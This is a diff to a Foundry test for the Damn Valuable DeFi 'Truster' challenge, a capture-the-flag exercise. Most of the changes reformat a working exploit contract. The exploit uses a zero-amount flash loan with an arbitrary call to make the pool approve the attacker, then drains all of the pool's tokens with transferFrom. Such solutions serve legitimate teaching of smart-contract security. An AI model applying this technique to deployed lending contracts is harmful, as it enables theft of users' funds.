@@ -10,7 +10,7 @@ contract TrusterChallenge is Test {
     address deployer = makeAddr("deployer");
     address player = makeAddr("player");
     address recovery = makeAddr("recovery");
-    
+
     uint256 constant TOKENS_IN_POOL = 1_000_000e18;
 
     DamnValuableToken public token;
@@ -54,7 +54,6 @@ contract TrusterChallenge is Test {
         // exploit
         Attacker attacker = new Attacker(pool, token, recovery);
         attacker.run();
-        
     }
 
     /**
@@ -70,33 +69,23 @@ contract TrusterChallenge is Test {
     }
 }
 
-
 contract Attacker {
     TrusterLenderPool public pool;
     DamnValuableToken public token;
     address recovery;
 
-    constructor(
-        TrusterLenderPool _pool,
-        DamnValuableToken _token,
-        address _recovery
-    ) {
+    constructor(TrusterLenderPool _pool, DamnValuableToken _token, address _recovery) {
         pool = _pool;
         token = _token;
         recovery = _recovery;
-
     }
 
-    function run () public {
-
-    bytes memory data = abi.encodeWithSelector(
-            token.approve.selector,
-            address(this),
-            token.balanceOf(address(pool))
-        );
+    function run() public {
+        bytes memory data =
+            abi.encodeWithSelector(token.approve.selector, address(this), token.balanceOf(address(pool)));
         // target is token contract, because pool call it, pool is msg.sender
 
         pool.flashLoan(0, address(this), address(token), data);
         token.transferFrom(address(pool), recovery, token.balanceOf(address(pool)));
-
-}}
+    }
+}
